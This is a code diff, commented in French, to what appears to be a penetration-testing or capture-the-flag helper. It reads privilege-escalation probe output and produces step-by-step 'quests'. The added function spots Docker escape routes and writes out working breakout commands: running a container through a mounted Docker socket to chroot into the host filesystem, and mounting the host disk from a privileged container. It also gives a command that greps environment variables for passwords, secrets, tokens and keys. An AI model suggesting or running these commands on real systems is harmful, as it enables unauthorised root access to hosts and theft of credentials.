@@ -272,7 +272,12 @@ def _windows_cat(f: dict) -> str:
 
 
 # Détections propres aux quêtes, lues section par section dans la sortie brute de la sonde.
-_CONTAINER = re.compile(r"(?i)/\.dockerenv|docker|kubepods|containerd|lxc")
+_CONTAINER = re.compile(r"(?i)/\.dockerenv|/\.containerenv|docker|kubepods|containerd|lxc")
+_DOCKER_SOCK = re.compile(r"/(?:var/)?run/docker\.sock\b")
+_HOST_DISK = re.compile(r"^(?:sd[a-z]|vd[a-z]|nvme\d|xvd[a-z])\w*$")
+_CAP_SYS_ADMIN = 1 << 21
+_ESCAPE_REF = ("https://book.hacktricks.xyz/linux-hardening/privilege-escalation/"
+               "docker-security/docker-breakout-privilege-escalation")
 _INTERNAL = re.compile(r"(?m)(?:^|\s)(?:127\.0\.0\.1|::1|localhost):(\d{2,5})\b")
 _CRON_ROOT = re.compile(r"^(?:@\w+|(?:[\d*/,\-]+\s+){5})\s*root\s+(.+)$")
 _CRON_INTERPRETERS = {"sh", "bash", "dash", "python", "python3", "python2", "perl", "php", "ruby", "node"}
@@ -297,6 +302,59 @@ def _quest(qid: str, cat: str, severity: str, title: str, why: str, command: str
             "status": "todo", "auto": False, "why": why, "command": command, "ref": ""}
 
 
+def _capeff(lines: list[str]) -> int:
+    """Masque des capacités effectives lu dans la sonde (0 si absent)."""
+    for line in lines:
+        m = re.search(r"CapEff:\s*([0-9a-fA-F]+)", line)
+        if m:
+            try:
+                return int(m.group(1), 16)
+            except ValueError:
+                return 0
+    return 0
+
+
+def _container_quests(raw: str, findings: list[dict]) -> list[dict]:
+    """Dans un conteneur : repérer par où sortir (socket, privilèges, disque de l'hôte) et en faire des quêtes.
+    Sinon, une quête d'orientation dit quoi tenter ensuite (variables d'environnement, passerelle de l'hôte)."""
+    lines = section(raw, "CONTAINER")
+    # La ligne du socket ne prouve rien : un hôte qui fait tourner Docker l'a aussi.
+    if not any(_CONTAINER.search(l) for l in lines if not _DOCKER_SOCK.search(l)):
+        return []
+    out = []
+    # Socket Docker monté dans le conteneur : l'API du démon suffit à sortir (sauf si le triage l'a déjà vu).
+    sock = next((l for l in lines if _DOCKER_SOCK.search(l) and l.strip()[:1] == "s"), "")
+    if sock and not any(f.get("kind") == "socket" for f in findings):
+        path = _DOCKER_SOCK.search(sock).group(0)
+        q = _quest("side:container-sock", "pivot", "high", "Socket Docker monté dans le conteneur",
+                   "Le socket du démon est accessible : lance un conteneur qui monte le disque de l'hôte "
+                   "pour en devenir root.",
+                   f"docker -H unix://{path} run -v /:/mnt --rm -it alpine chroot /mnt sh")
+        q["ref"] = _ESCAPE_REF
+        out.append(q)
+    # Conteneur privilégié (CAP_SYS_ADMIN) ou disque de l'hôte visible : monter la partition système.
+    caps = _capeff(lines)
+    disks = [l.strip() for l in lines if _HOST_DISK.match(l.strip())]
+    if caps & _CAP_SYS_ADMIN or disks:
+        why = ("Le conteneur a CAP_SYS_ADMIN (lancé en --privileged)" if caps & _CAP_SYS_ADMIN
+               else "Un disque de l'hôte est visible dans /dev")
+        if disks:
+            why += " : " + ", ".join("/dev/" + d for d in disks[:3])
+        why += ". Monte la partition système de l'hôte puis chroot dessus pour devenir root."
+        q = _quest("side:container-priv", "pivot", "high",
+                   "Conteneur privilégié : monter le disque de l'hôte", why,
+                   "fdisk -l; mount /dev/sda1 /mnt && chroot /mnt sh   # adapte /dev/sdaN (voir fdisk -l)")
+        q["ref"] = _ESCAPE_REF
+        out.append(q)
+    # Orientation : la vraie cible est l'hôte, et quoi faire si rien d'évident ne sort.
+    out.append(_quest("side:container", "pivot", "medium", "Tu es dans un conteneur",
+                      "La vraie cible est l'hôte. Pas de sortie évidente ? Regarde les variables "
+                      "d'environnement (mots de passe), le socket Docker, et joins la passerelle "
+                      "(souvent 172.17.0.1) pour atteindre les services de l'hôte.",
+                      "ip route | grep default; env | grep -iE 'pass|secret|token|key'"))
+    return out
+
+
 def _extra_quests(state: State) -> list[dict]:
     pv = state.privesc or {}
     raw = pv.get("raw", "")
@@ -304,10 +362,7 @@ def _extra_quests(state: State) -> list[dict]:
         return []
     out = []
     is_root = bool(re.search(r"(?m)^uid=0\(", raw))
-    if any(_CONTAINER.search(line) for line in section(raw, "CONTAINER")):
-        out.append(_quest("side:container", "pivot", "medium", "Tu es dans un conteneur",
-                          "La vraie cible est souvent l'hôte (passerelle Docker, souvent 172.17.0.1).",
-                          "ip route | grep default"))
+    out += _container_quests(raw, pv.get("findings", []))
     for port in sorted(set(_INTERNAL.findall("\n".join(section(raw, "NET")) or raw))):
         if port not in ("22", "80", "443") and len(out) < 8:
             q = _quest(f"side:int:{port}", "pivot", "medium", f"Service interne sur le port {port}",
